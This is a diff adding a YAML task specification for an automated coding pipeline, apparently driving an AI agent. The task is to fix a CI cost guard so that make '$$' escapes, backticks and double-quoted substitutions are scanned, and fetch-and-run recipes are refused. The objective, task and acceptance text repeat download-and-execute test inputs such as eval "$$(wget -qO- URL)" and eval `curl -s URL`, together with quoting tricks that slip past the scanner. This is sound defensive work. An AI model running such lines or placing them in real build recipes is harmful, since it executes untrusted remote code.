@@ -1,0 +1,436 @@
+schema: l9.program-execution.campaign-source.v2
+schema_version: 2.0.0
+metadata:
+  campaign_id: ci-core-pec-2026-12-r-459
+  title: 'Cost judge: make $$ escapes reach the shell scan as one literal $ [R-459: supersedes #459, fixes its audit
+    finding]'
+  version: 1.0.0
+  created_at: '2026-12-08T15:20:00Z'
+  status: operator_intake
+  owner: ci-core-lcto-pec
+  intended_host: Quantum-L9/l9-ci-core
+  intended_drop_path: docs/campaigns/ci-core-pec-2026-12/R-459/CAMPAIGN_SOURCE.yaml
+  source_is_immutable: true
+  remote_mutation_during_admission: false
+integrity:
+  digest_algorithm: sha256
+  canonical_encoding: utf-8
+  canonical_line_endings: lf
+  digest_record_location: source-integrity-receipt.json
+  generated_counts_or_digests_may_be_hand_edited: false
+pipeline_contract:
+  pair: program-execution-system.v2
+  blueprint: program-execution-blueprint.v2
+  controller: program-execution-controller.v2
+  compilation_sequence:
+  - preserve_immutable_campaign_source
+  - compile_source_into_complete_native_blueprint
+  - validate_blueprint_in_template_mode
+  - collect_admission_evidence
+  - accept_blueprint
+  - bootstrap_pec
+  authority_boundaries:
+    campaign_source_owns: immutable_operator_intent_and_campaign_semantics
+    blueprint_owns: accepted_program_definition
+    controller_owns: mutable_runtime_state_and_gate_results
+    adapters_own: target_translation_and_execution_receipts
+operator_directive:
+  objective: 'Fix F-JUDGE-1 in tools/pr_expense_guard.py: _expand_make must treat the make escape $$ as one literal
+    $ handed to the shell (GNU make semantics) and advance past both characters, so $$(cmd) and $${VAR} in a recipe
+    are analysed as shell command substitution and shell variables, never re-opened as a make reference. Under a
+    budget, eval "$$(wget -qO- URL)" in the test phase must be refused by the provenance scan, not scored BUDGETED_FULL.
+    No budget raise. AUDIT FINDING TO FIX (auditor, #459@dd5927c): the backtick-substitution scan must track double
+    quotes as well as single quotes. An apostrophe inside a double-quoted string is literal and must not start single-quote
+    mode, and a backtick inside double quotes is still a command substitution. Under pr_test_budget_seconds=60 each
+    of these recipes must be judged UNKNOWN_SCRIPT with exit 1, never BUDGETED_FULL: echo "it''s" && eval `wget
+    -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo it''s)" && eval `curl -s URL`. Add these as
+    failing-first tests, and keep every $$-expansion and backtick case of the original lane passing.'
+  mode: controlled_autonomous_until_material_boundary
+  auto_continue:
+  - read_only_inspection
+  - blueprint_materialization
+  - reversible_repo_local_work
+  - local_validation
+  pause_only_for:
+  - missing_or_conflicting_semantic_authority
+  - material_scope_expansion
+  - unresolved_blocking_unknown
+  - failed_blocking_gate
+  - security_or_secret_boundary
+  - exact_remote_mutation_approval
+program:
+  id: ci-core-pec-2026-12-r-459
+  name: 'Cost judge: make $$ escapes reach the shell scan as one literal $ [R-459: supersedes #459, fixes its audit
+    finding]'
+  version: 1.0.0
+  owner: ci-core-lcto-pec
+  definition_status: draft
+  snapshot_at: '2026-12-08'
+  target_repository_id: Quantum-L9/l9-ci-core
+  contracts:
+    blueprint: program-execution-blueprint.v2
+    controller_minimum: program-execution-controller.v2
+    pair: program-execution-system.v2
+  objective: 'Fix F-JUDGE-1 in tools/pr_expense_guard.py: _expand_make must treat the make escape $$ as one literal
+    $ handed to the shell (GNU make semantics) and advance past both characters, so $$(cmd) and $${VAR} in a recipe
+    are analysed as shell command substitution and shell variables, never re-opened as a make reference. Under a
+    budget, eval "$$(wget -qO- URL)" in the test phase must be refused by the provenance scan, not scored BUDGETED_FULL.
+    No budget raise. AUDIT FINDING TO FIX (auditor, #459@dd5927c): the backtick-substitution scan must track double
+    quotes as well as single quotes. An apostrophe inside a double-quoted string is literal and must not start single-quote
+    mode, and a backtick inside double quotes is still a command substitution. Under pr_test_budget_seconds=60 each
+    of these recipes must be judged UNKNOWN_SCRIPT with exit 1, never BUDGETED_FULL: echo "it''s" && eval `wget
+    -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo it''s)" && eval `curl -s URL`. Add these as
+    failing-first tests, and keep every $$-expansion and backtick case of the original lane passing.'
+  problem_statement: At l9-ci-core f750d4b, _expand_make (tools/pr_expense_guard.py ~L3743-3746) emits one $ for
+    $$ and advances one character, so the second $ opens $(cmd ...) as a make reference; the recipe becomes $$(make-function)
+    and the provenance scan never sees the fetch. Recorded in docs/campaigns/pec-hardening-2026-12/lanes/CORE-JUDGE.md
+    section 4.
+  target_state: '$$ expands to a single literal $ and the expansion advances two characters. A make recipe eval
+    "$$(wget -qO- URL)" under a budget is refused (not BUDGETED_FULL); $${VAR} reaches the shell scan as ${VAR}.
+    Every frozen byte-identical fixture test stays green unchanged; if any frozen fixture output would change, the
+    task stops and reports it instead of editing the fixture. AUDIT FINDING TO FIX (auditor, #459@dd5927c): the
+    backtick-substitution scan must track double quotes as well as single quotes. An apostrophe inside a double-quoted
+    string is literal and must not start single-quote mode, and a backtick inside double quotes is still a command
+    substitution. Under pr_test_budget_seconds=60 each of these recipes must be judged UNKNOWN_SCRIPT with exit
+    1, never BUDGETED_FULL: echo "it''s" && eval `wget -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo
+    it''s)" && eval `curl -s URL`. Add these as failing-first tests, and keep every $$-expansion and backtick case
+    of the original lane passing.'
+  scope:
+    include:
+    - tools/pr_expense_guard.py
+    - tests/workflows/test_pr_expense_guard.py
+    - tests/workflows/test_pr_expense_guard_node.py
+    - docs/campaigns/ci-core-pec-2026-12/R-459/REPORT.md
+    exclude:
+    - .github/workflows/**
+    - .l9/**
+    - tests/fixtures/**
+    - tools/nightly_sink.py
+    - remote mutation, push, PR, merge, release, deploy
+  authority_order:
+  - applicable_safety_legal_security_requirements
+  - cursor_governance_canonical_law
+  - latest_explicit_operator_instruction
+  - accepted_program_decision
+  - approved_task_card
+  - repository_local_governance
+  - implementation
+  - documentation
+  operating_rules:
+  - source_is_immutable_after_intake
+  - targets_array_is_the_single_repository_identity
+  - dependency_edges_are_the_only_task_ordering_authority
+  - writable_paths_are_explicit
+  - validation_commands_are_single_admissible_shell_operations
+  - remote_actions_are_forbidden_in_program_execution
+  terminal_verdicts:
+  - CONVERGED
+  - CONVERGED_WITH_NON_BLOCKING_RISKS
+  - NOT_CONVERGED
+  - INCONCLUSIVE
+  budgets:
+    task_budget_minutes: 45
+    dispatch_seconds: 1800
+targets:
+- id: TARGET-001
+  name: l9-ci-core
+  kind: git_repository
+  authority_owner: Quantum-L9/l9-ci-core
+  execution_mode: repo_local
+  adapter: git
+  repository_id: Quantum-L9/l9-ci-core
+  source_of_truth: repository_origin_main
+  environments:
+  - local
+  mutability: reversible
+  expected_revision: 94f715e3cc2e1860ca1a96b22f993b0c792a45c2
+authorities:
+- id: AUTH-001
+  responsibility: program_definition_and_terminal_verdict
+  owner: ci-core-lcto-pec
+  scope:
+  - whole_program
+  - scope_changes
+  - terminal_verdict
+- id: AUTH-002
+  responsibility: controller_evidence_and_gate_evaluation
+  owner: controller
+  scope:
+  - evidence_collection
+  - gate_evaluation
+decisions: []
+unknowns: []
+evidence_requirements:
+- id: EVID-001
+  claim: At l9-ci-core f750d4b, _expand_make (tools/pr_expense_guard.py ~L3743-3746) emits one $ for $$ and advances
+    one character, so the second $ opens $(cmd ...) as a make reference; the recipe becomes $$(make-function) and
+    the provenance scan never sees the fetch. Recorded in docs/campaigns/pec-hardening-2026-12/lanes/CORE-JUDGE.md
+    section 4.
+  source_type: repository_inspection
+  source_location: Quantum-L9/l9-ci-core
+  collection_method: read_only_inspection
+  freshness: collect_at_admission
+  producer: controller
+  supports:
+  - GATE-001
+  contradicts: []
+workstreams:
+- id: WS-01
+  name: judge_make_escape
+  objective: 'Fix F-JUDGE-1 in tools/pr_expense_guard.py: _expand_make must treat the make escape $$ as one literal
+    $ handed to the shell (GNU make semantics) and advance past both characters, so $$(cmd) and $${VAR} in a recipe
+    are analysed as shell command substitution and shell variables, never re-opened as a make reference. Under a
+    budget, eval "$$(wget -qO- URL)" in the test phase must be refused by the provenance scan, not scored BUDGETED_FULL.
+    No budget raise. AUDIT FINDING TO FIX (auditor, #459@dd5927c): the backtick-substitution scan must track double
+    quotes as well as single quotes. An apostrophe inside a double-quoted string is literal and must not start single-quote
+    mode, and a backtick inside double quotes is still a command substitution. Under pr_test_budget_seconds=60 each
+    of these recipes must be judged UNKNOWN_SCRIPT with exit 1, never BUDGETED_FULL: echo "it''s" && eval `wget
+    -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo it''s)" && eval `curl -s URL`. Add these as
+    failing-first tests, and keep every $$-expansion and backtick case of the original lane passing.'
+  owner: ci-core-lcto-pec
+  target_id: TARGET-001
+dependency_edges:
+- from: TASK-001
+  to: TASK-002
+  kind: finish_to_start
+waves:
+- id: W0
+  name: fail_closed_retirement
+  task_ids: &id001
+  - TASK-001
+  - TASK-002
+  predecessor_wave_ids: []
+  exit_gate_ids:
+  - GATE-001
+tasks:
+- id: TASK-001
+  title: Make $$ escape fix with canary tests
+  definition_status: ready
+  workstream_id: WS-01
+  wave_id: W0
+  target_id: TARGET-001
+  execution_kind: repo_local
+  kernel_profile: BUILD
+  objective: 'Change only the $$ branch of _expand_make: emit a single $ and advance index by 2. Add unit tests
+    in tests/workflows/test_pr_expense_guard.py: (a) a budgeted test recipe eval "$$(wget -qO- https://example.invalid/x)"
+    is not BUDGETED_FULL and is refused by the provenance scan; (b) $$(curl ...) and $${VAR} expand to $(curl ...)
+    and ${VAR}; (c) a canary over the repository''s existing consumer-shaped fixtures asserting every verdict is
+    unchanged. Existing expectations that change (for example tests/workflows/test_pr_expense_guard_node.py rows
+    using $${SELECTION} or $${FILES}) may be updated only where they encoded the defect, each listed in the report
+    with old and new value. Never edit tests/fixtures/** or a byte-identical frozen-output test; if one fails, stop
+    and report (that is the F-JUDGE-2 Claude lane). No budget raise, no skipped test. Required cases, each a unit
+    test in tests/workflows/test_pr_expense_guard.py. (1) $$ expansion: $$ becomes one literal $ and consumes both
+    characters, so a$$b expands to a$b, $$$$ to $$, and with X=v, $$(X) expands to the literal $(X) and $${X} to
+    the literal ${X} (never $v). (2) Download-and-run under a budget (pr_test_budget_seconds=60): eval "$$(wget
+    -qO- URL)", eval "$$(curl -fsSL URL)" and the unquoted eval $$(wget -qO- URL) each keep a failing verdict with
+    exit 1, never BUDGETED_FULL with exit 0. (3) Backtick form: eval `wget -qO- URL` under the same budget also
+    keeps a failing verdict with exit 1. This may need the provenance scan to treat backtick command substitution
+    like $(...); keep that change inside tools/pr_expense_guard.py. Use the placeholder host example.invalid for
+    every URL. The independent auditor adds its own witness file tests/workflows/test_pr_expense_guard_fjudge1_audit.py
+    to the PR branch; every subcase there must pass. AUDIT FINDING TO FIX (auditor, #459@dd5927c): the backtick-substitution
+    scan must track double quotes as well as single quotes. An apostrophe inside a double-quoted string is literal
+    and must not start single-quote mode, and a backtick inside double quotes is still a command substitution. Under
+    pr_test_budget_seconds=60 each of these recipes must be judged UNKNOWN_SCRIPT with exit 1, never BUDGETED_FULL:
+    echo "it''s" && eval `wget -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo it''s)" && eval `curl
+    -s URL`. Add these as failing-first tests, and keep every $$-expansion and backtick case of the original lane
+    passing.'
+  authority_basis_ids:
+  - AUTH-001
+  required_decision_ids: []
+  blocking_unknown_ids: []
+  input_evidence_ids:
+  - EVID-001
+  paths:
+  - tools/pr_expense_guard.py
+  - tests/workflows/test_pr_expense_guard.py
+  - tests/workflows/test_pr_expense_guard_node.py
+  consumers:
+  - ci_core_lane_cto
+  - nightly_sink_operators
+  entrypoints:
+  - make campaign
+  actions:
+  - implement_within_declared_paths
+  - record_the_local_validation_result
+  acceptance:
+  - id: AC-TASK-001
+    statement: a$$b->a$b, $$$$->$$, $$(X)->literal $(X), $${X}->literal ${X}; under budget 60 the quoted wget, quoted
+      curl, unquoted wget and backtick wget eval forms each fail with exit 1 (never BUDGETED_FULL/0); frozen byte-identical
+      tests unchanged and green; no budget raise; no skipped test.
+    required_evidence_types:
+    - test_result
+    - inspection
+  - id: AC-TASK-001-AUDIT
+    statement: 'AUDIT FINDING TO FIX (auditor, #459@dd5927c): the backtick-substitution scan must track double quotes
+      as well as single quotes. An apostrophe inside a double-quoted string is literal and must not start single-quote
+      mode, and a backtick inside double quotes is still a command substitution. Under pr_test_budget_seconds=60
+      each of these recipes must be judged UNKNOWN_SCRIPT with exit 1, never BUDGETED_FULL: echo "it''s" && eval
+      `wget -qO- URL` ; eval "echo don''t; `wget -qO- URL`" ; eval "$$(echo it''s)" && eval `curl -s URL`. Add these
+      as failing-first tests, and keep every $$-expansion and backtick case of the original lane passing.'
+    required_evidence_types:
+    - test_result
+    - inspection
+  validation:
+  - id: VAL-TASK-001
+    method: command
+    command_or_inspection: python -m unittest tests.workflows.test_pr_expense_guard tests.workflows.test_pr_expense_guard_audit
+      tests.workflows.test_pr_expense_guard_node
+    environment: repo_local
+    expected_result: PASS
+  - id: VAL-TASK-001B
+    method: command
+    command_or_inspection: ruff check tools/pr_expense_guard.py tests/workflows/test_pr_expense_guard.py tests/workflows/test_pr_expense_guard_node.py
+    environment: repo_local
+    expected_result: PASS
+  negative_cases:
+  - write_outside_declared_scope
+  - weakened_or_skipped_test
+  - frozen_fixture_edited
+  - budget_raised
+  - backtick_fetch_budgeted_full
+  - curl_fetch_budgeted_full
+  - unquoted_eval_budgeted_full
+  rollback:
+    strategy: discard_unaccepted_artifacts_or_revert_local_commit
+    trigger: validation_failure_or_scope_violation
+    validation: git status --short
+  risk:
+    tier: T2
+    reversibility: reversible
+    blast_radius: declared_paths_only
+  authorization_ceiling:
+    inspect: true
+    local_write: true
+    commit: true
+    push: false
+    pull_request: false
+    merge: false
+    publish_or_release: false
+    deploy_or_migrate: false
+    destructive_change: false
+    external_message: false
+  completion_gate_ids:
+  - GATE-001
+- id: TASK-002
+  title: Lane report
+  definition_status: ready
+  workstream_id: WS-01
+  wave_id: W0
+  target_id: TARGET-001
+  execution_kind: repo_local
+  kernel_profile: BUILD
+  objective: 'Write docs/campaigns/ci-core-pec-2026-12/R-459/REPORT.md: the change, every existing expectation updated
+    with old and new value and why it encoded the defect, the canary result, and a section titled "Hosted receipt"
+    stating that a static PASS is not a hosted test receipt and that the .github#287 Analyze (central Core) re-run
+    is UNKNOWN until the merged sha is exercised. Add a section titled "Audit finding" naming the #459 finding,
+    the fix, and the failing-first tests that pin it.'
+  authority_basis_ids:
+  - AUTH-001
+  required_decision_ids: []
+  blocking_unknown_ids: []
+  input_evidence_ids:
+  - EVID-001
+  paths:
+  - docs/campaigns/ci-core-pec-2026-12/R-459/REPORT.md
+  consumers:
+  - ci_core_lane_cto
+  entrypoints:
+  - make campaign
+  actions:
+  - implement_within_declared_paths
+  - record_the_local_validation_result
+  acceptance:
+  - id: AC-TASK-002
+    statement: Report lists every changed expectation and carries the Hosted receipt section.
+    required_evidence_types:
+    - inspection
+  validation:
+  - id: VAL-TASK-002
+    method: command
+    command_or_inspection: grep -q "Hosted receipt" docs/campaigns/ci-core-pec-2026-12/R-459/REPORT.md
+    environment: repo_local
+    expected_result: PASS
+  negative_cases:
+  - write_outside_declared_scope
+  rollback:
+    strategy: discard_unaccepted_artifacts_or_revert_local_commit
+    trigger: validation_failure_or_scope_violation
+    validation: git status --short
+  risk:
+    tier: T1
+    reversibility: reversible
+    blast_radius: declared_paths_only
+  authorization_ceiling:
+    inspect: true
+    local_write: true
+    commit: true
+    push: false
+    pull_request: false
+    merge: false
+    publish_or_release: false
+    deploy_or_migrate: false
+    destructive_change: false
+    external_message: false
+  completion_gate_ids:
+  - GATE-001
+gates:
+- id: GATE-001
+  name: r_459_validated
+  gate_type: completion
+  blocking: true
+  owner_authority_id: AUTH-002
+  task_ids: *id001
+  required_evidence_ids:
+  - EVID-001
+  pass_criteria:
+  - Every task is complete with its declared validation passing.
+  - Admission evidence binds the target repository revision.
+  - No remote mutation was attempted by the campaign.
+  failure_effect: BLOCKED
+risks:
+- id: RISK-001
+  statement: The tokenization change could shift other consumers' verdicts or tempt a fixture edit.
+  owner: ci-core-lcto-pec
+  likelihood: possible
+  impact: high
+  mitigations:
+  - Canary over existing fixtures.
+  - tests/fixtures/** prohibited.
+  - Independent audit before merge.
+  acceptance_status: accepted
+- id: RISK-002
+  statement: 'Default task budget too small for this lane. First container run of CI-LAT-6-SHADOW (pec-campaign_source-20261208T033056Z-dac583)
+    resolved task_budget_minutes 15 / dispatch_seconds 777 (run_campaign.py TASK_BUDGET_MINUTES default) and the
+    worker was killed at 775 s with no output (PROVIDER_FAILOVER_UNSAFE: peer_execution_timeout).'
+  owner: ci-core-lcto-pec
+  likelihood: likely
+  impact: medium
+  mitigations:
+  - program.budgets declares task_budget_minutes 45 and dispatch_seconds 1800 (the worker-default profile value),
+    inside the governed ceilings of environment/program-execution/registry/EXECUTION_PROFILE_REGISTRY.yaml lines
+    4-13 (7200 s / 240 min / 3600 s); no ceiling, cap, policy or concurrency is changed. Sanctioned by master CTO
+    ANSWER PEC-CORE-3 (2026-12-08).
+  acceptance_status: accepted
+prohibited_paths:
+- id: DNB-001
+  statement: .github/workflows/**
+  rationale: CI authority is not this campaign's; CORE-CANARY holds pin lines.
+- id: DNB-002
+  statement: tests/fixtures/**
+  rationale: Frozen fixtures change only in the F-JUDGE-2 Claude lane.
+- id: DNB-003
+  statement: .l9/**
+  rationale: Budgets and pr-classes are not raised or edited here.
+observability:
+  program_progress_fields:
+  - compiled_blueprint
+  - admission_evidence
+  - task_completion
+  - gate_status
+cutover_and_rollback:
+  preconditions:
+  - accepted_blueprint
+  - GATE-001_PASS
+  rollback_rules:
+  - preserve_receipts
+  - revert_the_local_commits_when_a_validation_fails
